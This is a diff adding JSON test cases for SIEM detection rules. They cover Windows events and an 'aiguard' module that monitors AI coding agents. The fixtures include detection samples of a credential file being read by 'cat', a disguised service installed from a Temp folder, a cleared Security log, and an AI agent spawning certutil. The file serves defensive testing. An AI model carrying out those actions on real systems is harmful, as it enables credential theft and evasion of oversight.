+       "level": "0",
+       "channel": "Security",
+       "computer": "KETOAN-PC01",
+       "severityValue": "AUDIT_SUCCESS",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "deviceDescription": "HID-compliant mouse",
+       "className": "Mouse"
+      }
+     }
+    },
+    "expect": {
+     "rule": "100778",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/service-from-temp-100779",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Service Control Manager",
+       "eventID": "7045",
+       "level": "4",
+       "channel": "System",
+       "computer": "KETOAN-PC01",
+       "severityValue": "INFORMATION",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "serviceName": "WinUpdSvc",
+       "imagePath": "C:\\Users\\an\\AppData\\Local\\Temp\\upd.exe",
+       "serviceType": "user mode service",
+       "startType": "auto start",
+       "accountName": "LocalSystem"
+      }
+     }
+    },
+    "expect": {
+     "rule": "100779",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/service-from-program-files-stays-61138",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Service Control Manager",
+       "eventID": "7045",
+       "level": "4",
+       "channel": "System",
+       "computer": "KETOAN-PC01",
+       "severityValue": "INFORMATION",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "serviceName": "Zalo Update",
+       "imagePath": "\"C:\\Program Files\\Zalo\\update.exe\"",
+       "serviceType": "user mode service",
+       "startType": "auto start",
+       "accountName": "LocalSystem"
+      }
+     }
+    },
+    "expect": {
+     "rule": "61138"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/security-log-cleared-100780",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-Eventlog",
+       "eventID": "1102",
+       "level": "4",
+       "channel": "Security",
+       "computer": "KETOAN-PC01",
+       "severityValue": "INFORMATION",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "subjectUserName": "an",
+       "subjectDomainName": "KETOAN-PC01"
+      }
+     }
+    },
+    "expect": {
+     "rule": "100780",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/policy-loaded-100340",
+  "events": [
+   {
+    "fixture": "policy-loaded",
+    "expect": {
+     "rule": "100340",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/policy-signature-invalid-100341",
+  "events": [
+   {
+    "fixture": "policy-signature-invalid",
+    "expect": {
+     "rule": "100341",
+     "level": 12,
+     "group": "ai_guard_tamper"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/policy-load-error-100342",
+  "events": [
+   {
+    "fixture": "policy-load-error",
+    "expect": {
+     "rule": "100342",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/process-allowed-100301",
+  "events": [
+   {
+    "fixture": "process-allowed",
+    "expect": {
+     "rule": "100301",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/process-unlisted-100302",
+  "events": [
+   {
+    "fixture": "process-unlisted",
+    "expect": {
+     "rule": "100302",
+     "level": 7
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/process-denied-100303",
+  "events": [
+   {
+    "fixture": "process-denied",
+    "expect": {
+     "rule": "100303",
+     "level": 10,
+     "group": "ai_violation"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/process-denied-killed-100304",
+  "events": [
+   {
+    "fixture": "process-denied-killed",
+    "expect": {
+     "rule": "100304",
+     "level": 12,
+     "group": "ai_blocked"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/process-unlisted-killed-strict-100304",
+  "events": [
+   {
+    "fixture": "process-unlisted-killed",
+    "expect": {
+     "rule": "100304",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/process-denied-already-exited-100303",
+  "events": [
+   {
+    "fixture": "process-denied-gone",
+    "expect": {
+     "rule": "100303",
+     "level": 10
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/process-kill-failed-100305",
+  "events": [
+   {
+    "fixture": "process-denied-killed",
+    "expect": {
+     "rule": "100305",
+     "level": 13,
+     "group": "ai_block_failed"
+    },
+    "patch": {
+     "aiguard.result": "failed"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/child-exec-100310",
+  "events": [
+   {
+    "fixture": "child-exec",
+    "expect": {
+     "rule": "100310",
+     "level": 4
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/child-exec-high-risk-100311",
+  "events": [
+   {
+    "fixture": "child-exec-high",
+    "expect": {
+     "rule": "100311",
+     "level": 10
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/net-allowed-tool-100320",
+  "events": [
+   {
+    "fixture": "net-allowed",
+    "expect": {
+     "rule": "100320",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/net-browser-100321",
+  "events": [
+   {
+    "fixture": "net-browser",
+    "expect": {
+     "rule": "100321",
+     "level": 4,
+     "group": "ai_web"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/net-unknown-client-100322",
+  "events": [
+   {
+    "fixture": "net-unknown-client",
+    "expect": {
+     "rule": "100322",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/net-denied-tool-100323",
+  "events": [
+   {
+    "fixture": "net-denied",
+    "expect": {
+     "rule": "100323",
+     "level": 10,
+     "group": "ai_violation"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/net-unlisted-tool-100324",
+  "events": [
+   {
+    "fixture": "net-unlisted",
+    "expect": {
+     "rule": "100324",
+     "level": 6
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/inventory-allowed-100330",
+  "events": [
+   {
+    "fixture": "inventory-allowed",
+    "expect": {
+     "rule": "100330",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/inventory-denied-100331",
+  "events": [
+   {
+    "fixture": "inventory-denied",
+    "expect": {
+     "rule": "100331",
+     "level": 5
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/health-ok-elevated-100350",
+  "events": [
+   {
+    "fixture": "health",
+    "expect": {
+     "rule": "100350",
+     "level": 3
+    },
+    "patch": {
+     "aiguard.health.elevated": true
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/health-not-elevated-100352",
+  "events": [
+   {
+    "fixture": "health",
+    "expect": {
+     "rule": "100352",
+     "level": 9
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/health-stopped-100351",
+  "events": [
+   {
+    "fixture": "health-stopped",
+    "expect": {
+     "rule": "100351",
+     "level": 9,
+     "group": "ai_guard_tamper"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/data-access-mat-100390",
+  "events": [
+   {
+    "fixture": "data-access-mat",
+    "expect": {
+     "rule": "100390",
+     "level": 12,
+     "group": "data_guard"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/data-access-toimat-100391",
+  "events": [
+   {
+    "fixture": "data-access-toimat",
+    "expect": {
+     "rule": "100391",
+     "level": 14
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/data-access-toimat-killed-100392",
+  "events": [
+   {
+    "fixture": "data-access-toimat-killed",
+    "expect": {
+     "rule": "100392",
+     "level": 12,
+     "group": "ai_blocked"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/data-access-kill-failed-100393",
+  "events": [
+   {
+    "fixture": "data-access-toimat-killed",
+    "expect": {
+     "rule": "100393",
+     "level": 14
+    },
+    "patch": {
+     "aiguard.result": "failed"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/data-access-already-exited-100390",
+  "events": [
+   {
+    "fixture": "data-access-mat-gone",
+    "expect": {
+     "rule": "100390",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/classified-inside-100395",
+  "events": [
+   {
+    "fixture": "classified-inside",
+    "expect": {
+     "rule": "100395",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/classified-outside-mat-100396",
+  "events": [
+   {
+    "fixture": "classified-outside-mat",
+    "expect": {
+     "rule": "100396",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/classified-outside-toimat-100397",
+  "events": [
+   {
+    "fixture": "classified-outside-toimat",
+    "expect": {
+     "rule": "100397",
+     "level": 11
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/data-scan-100398",
+  "events": [
+   {
+    "fixture": "data-scan",
+    "expect": {
+     "rule": "100398",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/api-alert-ip-100401",
+  "events": [
+   {
+    "fixture": "api-alert-ip",
+    "expect": {
+     "rule": "100401",
+     "level": 5
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/api-block-mat-100403",
+  "events": [
+   {
+    "fixture": "api-block-mat",
+    "expect": {
+     "rule": "100403",
+     "level": 10,
+     "group": "ai_blocked"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/api-unparsable-100405",
+  "events": [
+   {
+    "fixture": "api-unparsable",
+    "expect": {
+     "rule": "100405",
+     "level": 6
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-alert-ip-100411",
+  "events": [
+   {
+    "fixture": "web-alert-ip",
+    "expect": {
+     "rule": "100411",
+     "level": 5
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-extension-started-100416",
+  "events": [
+   {
+    "fixture": "web-activity-started",
+    "expect": {
+     "rule": "100416",
+     "level": 2
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/repeated-denied-100360",
+  "events": [
+   {
+    "fixture": "process-denied",
+    "repeat": 2,
+    "expect_all": {
+     "rule": "100303"
+    }
+   },
+   {
+    "fixture": "process-denied",
+    "expect": {
+     "rule": "100360",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/repeated-denied-killed-100362",
+  "events": [
+   {
+    "fixture": "process-denied-killed",
+    "repeat": 2,
+    "expect_all": {
+     "rule": "100304"
+    }
+   },
+   {
+    "fixture": "process-denied-killed",
+    "expect": {
+     "rule": "100362",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/repeated-high-risk-exec-100361",
+  "events": [
+   {
+    "fixture": "child-exec-high",
+    "repeat": 4,
+    "expect_all": {
+     "rule": "100311"
+    }
+   },
+   {
+    "fixture": "child-exec-high",
+    "expect": {
+     "rule": "100361",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/api-repeated-blocks-100408",
+  "events": [
+   {
+    "fixture": "api-block-mat",
+    "repeat": 4,
+    "expect_all": {
+     "rule": "100403"
+    }
+   },
+   {
+    "fixture": "api-block-mat",
+    "expect": {
+     "rule": "100408",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/api-repeated-toimat-blocks-100408",
+  "events": [
+   {
+    "fixture": "api-block-toimat",
+    "repeat": 4,
+    "expect_all": {
+     "rule": "100404"
+    }
+   },
+   {
+    "fixture": "api-block-toimat",
+    "expect": {
+     "rule": "100408",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-repeated-toimat-blocks-100419",
+  "events": [
+   {
+    "fixture": "web-block-toimat",
+    "repeat": 4,
+    "expect_all": {
+     "rule": "100414"
+    }
+   },
+   {
+    "fixture": "web-block-toimat",
+    "expect": {
+     "rule": "100419",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/auditd-exec-100380",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.101:6001): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=6001 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=3 comm=\"claude\" exe=\"/usr/bin/node\" subj=unconfined key=\"cybereye_aiguard_exec\" type=EXECVE msg=audit(1765700000.101:6001): argc=2 a0=\"node\" a1=\"/usr/lib/node_modules/@anthropic-ai/claude-code/cli.js\" type=CWD msg=audit(1765700000.101:6001): cwd=\"/home/an\" type=PATH msg=audit(1765700000.101:6001): item=0 name=\"/usr/bin/node\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.101:6001): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100380",
+     "level": 7,
+     "group": "ai_realtime"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/auditd-cfg-100381",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.201:6002): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd a2=0 a3=0 items=1 ppid=2201 pid=6002 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=3 comm=\"cat\" exe=\"/usr/bin/cat\" subj=unconfined key=\"cybereye_aiguard_cfg\" type=CWD msg=audit(1765700000.201:6002): cwd=\"/home/an\" type=PATH msg=audit(1765700000.201:6002): item=0 name=\"/home/an/.claude/.credentials.json\" inode=5678 dev=08:01 mode=0100600 ouid=1000 ogid=1000 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.201:6002): proctitle=636174",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100381",
+     "level": 6
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/fibratus-windows-100370",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Fibratus",
+       "eventID": "1",
+       "level": "3",
+       "channel": "Application",
+       "computer": "KETOAN-PC01",
+       "severityValue": "WARNING",
+       "message": "CyberEye-aiguard - AI agent spawned high-risk LOLBin: claude.exe → certutil.exe",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "data": "CyberEye-aiguard - AI agent spawned high-risk LOLBin"
+      }
+     }
+    },
+    "expect": {
+     "rule": "100370",
+     "level": 10,
+     "group": "ai_realtime"
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/api-mixed-mat-toimat-blocks-100408",
+  "events": [
+   {
+    "fixture": "api-block-mat",
+    "repeat": 2,
+    "expect_all": {
+     "rule": "100403"
+    }
+   },
+   {
+    "fixture": "api-block-toimat",
+    "repeat": 2,
+    "expect_all": {
+     "rule": "100404"
+    }
+   },
+   {
+    "fixture": "api-block-mat",
+    "expect": {
+     "rule": "100408",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard/web-mixed-mat-toimat-blocks-100419",
+  "events": [
+   {
+    "fixture": "web-block-toimat",
+    "repeat": 2,
+    "expect_all": {
+     "rule": "100414"
+    }
+   },
+   {
+    "fixture": "web-block-mat",
+    "repeat": 2,
+    "expect_all": {
+     "rule": "100413"
+    }
+   },
+   {
+    "fixture": "web-block-toimat",
+    "expect": {
+     "rule": "100419",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "aiguard-may/net-office-app-web-domain-100325",
+  "events": [
+   {
+    "fixture": "net-unknown-client",
+    "patch": {
+     "aiguard.process.name": "Microsoft Word",
+     "aiguard.network.domain": "m365.cloud.microsoft",
+     "aiguard.network.kind": "web"
+    },
+    "expect": {
+     "rule": "100325",
+     "level": 4,
+     "not_rule": [
+      "100322"
+     ]
+    }
+   }
+  ]
+ }
+]
